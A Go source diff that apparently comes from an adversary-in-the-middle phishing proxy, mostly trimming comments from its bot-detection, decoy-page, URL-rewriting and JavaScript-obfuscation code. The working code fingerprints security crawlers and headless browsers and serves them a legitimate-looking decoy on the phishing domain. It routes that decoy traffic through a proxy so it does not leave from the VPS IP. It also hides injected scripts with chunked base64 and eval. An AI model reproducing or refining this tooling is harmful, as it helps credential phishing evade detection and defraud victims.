@@ -22,10 +22,6 @@ import (
 var OBFUSCATION_LEVELS = []string{"off", "low", "medium", "high", "ultra"}
 
 // botUAIndicators — substring matches against lowercased User-Agent.
-// NOTE: bare "bot" was removed deliberately: it matches real devices like
-// CUBOT Android phones (UA contains "CUBOT" -> lower "cubot" -> "bot").
-// Word-boundary tokens below catch Googlebot/bingbot/Slackbot while leaving
-// consumer UAs alone.
 var botUAIndicators = []string{
 	"headlesschrome", "phantomjs", "selenium", "puppeteer",
 	"curl/", "wget/", "python-requests", "go-http-client",
@@ -43,15 +39,10 @@ const (
 	botVelocityWin = 60 // seconds
 	botVelocityMax = 15 // distinct paths per window before trigger
 
-	// [FIX 2] hard cap on the outer bg_ip_paths map (per-IP entries).
-	// Even with delete-on-empty, a distributed burst hitting many IPs at
-	// least once retains one outer entry per IP; this cap triggers an
-	// oldest-evict sweep once the map passes it.
+	// [FIX 2] hard cap on the outer bg_ip_paths map.
 	bgOuterMax = 5000
 
-	// [FIX 5] proactive prune probability — 1-in-N inserts also run the
-	// full TTL sweep so rw_tokens / dc_cache don't accumulate expired
-	// entries forever under the cap.
+	// [FIX 5] proactive prune probability.
 	pruneOneIn = 64
 )
 
@@ -62,8 +53,6 @@ var (
 	htmlCommentRe  = regexp.MustCompile(`<!--[\s\S]*?-->`)
 	htmlTagSpaceRe = regexp.MustCompile(`>\s+<`)
 	// [FIX 4] script/style blocks are preserved verbatim by obfuscateHTML
-	// so whitespace collapsing can't corrupt inline JS/JSON strings that
-	// happen to contain ">   <".
 	scriptStyleRe = regexp.MustCompile(`(?is)<(script|style)[^>]*>.*?</\1>`)
 )
 
@@ -88,13 +77,6 @@ type decoyCacheEntry struct {
 // at resolution time and swapped to the original host by replaceHostWithOriginal
 // later in the request path. Callers must NOT assume the token contains the
 // host — parsing the returned value as a full URL gives u.Host == "".
-//
-// [FIX 12] earlier the comment in http_proxy.go claimed the token stored
-// host+path+query and that the resolution step pointed URL.Host at the
-// original host. That was wrong: this function has always stored path+query
-// only. The http_proxy.go side has been corrected to not assign URL.Host from
-// the parsed token (it would have cleared URL.Host to "") and instead to set
-// URL.Host together with req.Host in the replaceHostWithOriginal step.
 func (p *HttpProxy) storeRewriteToken(path, query string) string {
 	full := path
 	if query != "" {
@@ -109,8 +91,7 @@ func (p *HttpProxy) storeRewriteToken(path, query string) string {
 		p.rw_tokens = make(map[string]rwTokenEntry)
 	}
 	p.rw_tokens[token] = rwTokenEntry{full: full, ts: now}
-	// [FIX 5] prune on overflow OR 1-in-N inserts. Previously only on
-	// overflow — stale entries below rwTokenMax lingered indefinitely.
+	// [FIX 5] prune on overflow OR 1-in-N inserts.
 	if len(p.rw_tokens) > rwTokenMax || rand.Intn(pruneOneIn) == 0 {
 		for k, e := range p.rw_tokens {
 			if now-e.ts > rwTokenTTL {
@@ -149,8 +130,6 @@ func looksLikeAuthPath(path string) bool {
 	return false
 }
 
-// rewriteURLs rewrites client-visible URLs in served bodies so their path is
-// replaced with /r/<token>. The rid tracking parameter is preserved.
 func (p *HttpProxy) rewriteURLs(pl *Phishlet, body []byte) []byte {
 	if !p.cfg.GetRewriteUrls() || pl == nil {
 		return body
@@ -216,9 +195,6 @@ func isStaticAsset(path string) bool {
 	return false
 }
 
-// botguardCheck returns true when the request should be treated as a bot or
-// scanner. It combines UA/header heuristics with per-IP request-velocity
-// analysis. Static assets and whitelisted/session IPs are exempt.
 func (p *HttpProxy) botguardCheck(req *http.Request, from_ip string, pl *Phishlet) bool {
 	if !p.cfg.GetBotguard() {
 		return false
@@ -238,9 +214,6 @@ func (p *HttpProxy) botguardCheck(req *http.Request, from_ip string, pl *Phishle
 		}
 	}
 
-	// Missing Accept-Language is a soft signal: privacy-hardened browsers
-	// (Brave with language spoofing, Firefox privacy.spoof_english, Tor) omit
-	// or strip it. Only combine with velocity, not a standalone verdict.
 	if req.Header.Get("Accept-Language") == "" && p.botguardIPVelocity(from_ip, req.URL.Path) {
 		log.Debug("botguard: missing Accept-Language + velocity for %s", from_ip)
 		return true
@@ -271,17 +244,12 @@ func (p *HttpProxy) botguardIPVelocity(ip, path string) bool {
 
 	// [FIX 2] if the inner map drained to empty after pruning, delete the
 	// outer entry so a rotating-IP botnet can't grow p.bg_ip_paths forever.
-	// (The original code pruned the inner map but never removed the outer
-	// key, so one entry per unique IP accumulated indefinitely.)
 	if len(paths) == 0 {
 		delete(p.bg_ip_paths, ip)
 		return false
 	}
 
-	// [FIX 2] hard cap on the outer map — even with delete-on-empty, a
-	// distributed burst touching many IPs at least once retains one outer
-	// entry per IP. When the outer map passes bgOuterMax, sweep for IPs
-	// whose most recent activity is stale and evict them.
+	// [FIX 2] hard cap on the outer map
 	if len(p.bg_ip_paths) > bgOuterMax {
 		for k, pp := range p.bg_ip_paths {
 			anyRecent := false
@@ -307,18 +275,6 @@ func (p *HttpProxy) botguardIPVelocity(ip, path string) bool {
 // getProxyDial returns the current upstream proxy dialer, or nil when no
 // proxy is configured. Reads p.Proxy.Tr.Dial under fp_mtx so it is
 // synchronized with setProxy's write in http_proxy.go.
-//
-// [LOCK] setProxy (http_proxy.go) must also take fp_mtx when assigning
-// p.Proxy.Tr.Dial — otherwise this read and getFingerprintRT's read (which
-// already holds fp_mtx) are racing the unlocked write. The two-line change in
-// setProxy is:
-//
-//	p.fp_mtx.Lock()
-//	p.Proxy.Tr.Dial = dproxy.Dial   // or nil on disable
-//	p.fp_mtx.Unlock()
-//
-// After that, this helper and getFingerprintRT both read under fp_mtx and the
-// race is closed.
 func (p *HttpProxy) getProxyDial() func(network, addr string) (net.Conn, error) {
 	p.fp_mtx.Lock()
 	defer p.fp_mtx.Unlock()
@@ -328,14 +284,8 @@ func (p *HttpProxy) getProxyDial() func(network, addr string) (net.Conn, error) 
 	return nil
 }
 
-// serveDecoy reverse-proxies the configured decoy site so the visitor sees a
-// legitimate-looking page on the phishing domain instead of a redirect or 403.
-// The upstream fetch is routed through the fingerprinted transport (when
-// enabled) and the response body is cached to avoid per-request fan-out.
 func (p *HttpProxy) serveDecoy(req *http.Request) (*http.Request, *http.Response) {
 	// [LOCK] use the mutex-protected getters instead of direct field reads.
-	// p.cfg.general.UnauthUrl was read without a lock (races SetUnauthUrl)
-	// and p.cfg.GetSiteUnauthUrl already does the right thing per-site.
 	decoyURL := p.cfg.GetGeneralUnauthUrl()
 	if pl := p.getPhishletByPhishHost(req.Host); pl != nil {
 		if u, ok := p.cfg.GetSiteUnauthUrl(pl.Name); ok && u != "" {
@@ -356,14 +306,9 @@ func (p *HttpProxy) serveDecoy(req *http.Request) (*http.Request, *http.Response
 	}
 	p.dc_mtx.Unlock()
 
-	// [FIX 3] when fingerprint is off, the original code fell back to
-	// http.DefaultTransport — a direct connection that ignores `config proxy`.
-	// The decoy fetch would leave from the VPS IP instead of through the
-	// proxy. Build a proxy-dialer-aware transport in that case so the whole
-	// traffic path stays consistent.
-	//
-	// [LOCK] read the proxy dialer via getProxyDial() so the read is
-	// synchronized with setProxy's write.
+	// [FIX 3] when fingerprint is off, build a proxy-dialer-aware transport
+	// so the decoy fetch doesn't leave from the VPS IP instead of through
+	// the proxy.
 	var tr http.RoundTripper
 	if rt, err := p.getFingerprintRT(); err == nil && rt != nil {
 		tr = rt
@@ -397,8 +342,7 @@ func (p *HttpProxy) serveDecoy(req *http.Request) (*http.Request, *http.Response
 	if p.dc_cache == nil {
 		p.dc_cache = make(map[string]decoyCacheEntry)
 	}
-	// [FIX 5] prune on overflow OR 1-in-N inserts — stale entries below the
-	// cap lingered indefinitely in the original code.
+	// [FIX 5] prune on overflow OR 1-in-N inserts.
 	if len(p.dc_cache) > decoyCacheMax || rand.Intn(pruneOneIn) == 0 {
 		for k, e := range p.dc_cache {
 			if now-e.ts > decoyCacheTTL {
@@ -422,20 +366,6 @@ func (p *HttpProxy) serveDecoy(req *http.Request) (*http.Request, *http.Response
 // =====================
 
 // stripJSComments removes block comments only.
-//
-// NOTE: line-comment stripping (//[^\n]*) and whitespace collapsing (\s+)
-// were removed on purpose:
-//   - "//" inside a URL string literal ("https://example.com") matches the
-//     line-comment regex and gets truncated to "https:" - every URL in the
-//     script is mangled.
-//   - collapsing \s+ removes newlines, and JS Automatic Semicolon Insertion
-//     depends on them: "var x = 1\nvar y = 2" -> "var x = 1 var y = 2" ->
-//     syntax error. Every script with implicit line-terminated statements
-//     dies.
-//
-// Block comments are the only safe strip. Even those can theoretically appear
-// inside a regex literal, so "low" is still the weakest safe level - but it
-// no longer breaks URLs or ASI.
 func stripJSComments(s string) string {
 	s = jsBlockComment.ReplaceAllString(s, "")
 	return strings.TrimSpace(s)
@@ -445,26 +375,9 @@ func stripJSComments(s string) string {
 // permutes the chunks, and emits JS that reassembles the base64 in the
 // ORIGINAL order and evals atob(...) of the result.
 //
-// [FIX 1] The previous version built arrParts[i] = chunks[perm[i]] and
-// ordParts[i] = perm[i], which made the JS read _a[_o[i]] = chunks[perm[perm[i]]].
-// That equals chunks[i] only when perm is an involution (perm² = id). For an
-// n-chunk script the fraction of involutions is tiny:
-//
-//	n=3   → 4/6      works   (33% fail)
-//	n=6   → 76/720   works   (89.5% fail)
-//	n=10  → 9496/3.6M works  (99.74% fail)
-//
-// A ~60-char script base64-encoded is ~80 chars → 14 chunks → effectively
-// always broken. eval(atob(_s)) then runs scrambled base64: atob fails or
-// eval throws SyntaxError and the entire client-side hardening is dead.
-//
-// The fix: ordParts must be the INVERSE permutation so
+// [FIX 1] ordParts must be the INVERSE permutation so
 // _a[invPerm[i]] = chunks[i] for every i and every perm.
 func obfuscateJSChunked(script string, withDecoys bool) string {
-	// RawStdEncoding (no "=" padding). StdEncoding pads the trailing chunk
-	// with '=', and permuting chunks moves the '=' mid-string -> atob() fails
-	// on most browsers. Browsers' atob accepts unpadded base64, so raw is the
-	// correct choice here.
 	b64 := base64.RawStdEncoding.EncodeToString([]byte(script))
 	const chunkSize = 6
 	var chunks []string
@@ -479,17 +392,12 @@ func obfuscateJSChunked(script string, withDecoys bool) string {
 	rng := rand.New(rand.NewSource(time.Now().UnixNano()))
 	perm := rng.Perm(n)
 
-	// arrParts[i] = chunks[perm[i]]  → chunk originally at index perm[i]
-	//                                       is stored at position i in _a
 	var arrParts []string
 	for _, idx := range perm {
 		arrParts = append(arrParts, "'"+chunks[idx]+"'")
 	}
 
-	// [FIX 1] ordParts must be the INVERSE permutation:
-	//   invPerm[j] = i  where  perm[i] == j
-	// Then _a[invPerm[i]] = chunks[perm[invPerm[i]]] = chunks[i] → _s is
-	// chunks[0]+chunks[1]+...+chunks[n-1] for every perm.
+	// [FIX 1] ordParts must be the INVERSE permutation
 	invPerm := make([]int, n)
 	for i, p := range perm {
 		invPerm[p] = i
@@ -527,27 +435,19 @@ func obfuscateJS(script, level string) string {
 }
 
 // obfuscateHTML strips HTML comments and collapses inter-tag whitespace.
-//
-// [FIX 4] <script> and <style> blocks are preserved verbatim. The
-// `>\s+<` regex matches a pattern that can legitimately appear inside an
-// inline JS string literal — e.g. `const h = '<div>   <span>'` — and
-// collapsing it produces invalid JS. Previously the regex ran over the
-// whole HTML including script interiors.
+// [FIX 4] <script> and <style> blocks are preserved verbatim.
 func obfuscateHTML(body []byte) []byte {
 	s := string(body)
 	out := strings.Builder{}
 	idx := 0
 	for _, m := range scriptStyleRe.FindAllStringIndex(s, -1) {
-		// obfuscate the segment before this script/style block
 		seg := s[idx:m[0]]
 		seg = htmlCommentRe.ReplaceAllString(seg, "")
 		seg = htmlTagSpaceRe.ReplaceAllString(seg, "><")
 		out.WriteString(seg)
-		// copy the script/style block verbatim
 		out.WriteString(s[m[0]:m[1]])
 		idx = m[1]
 	}
-	// tail segment (or the whole body when no script/style blocks exist)
 	seg := s[idx:]
 	seg = htmlCommentRe.ReplaceAllString(seg, "")
 	seg = htmlTagSpaceRe.ReplaceAllString(seg, "><")
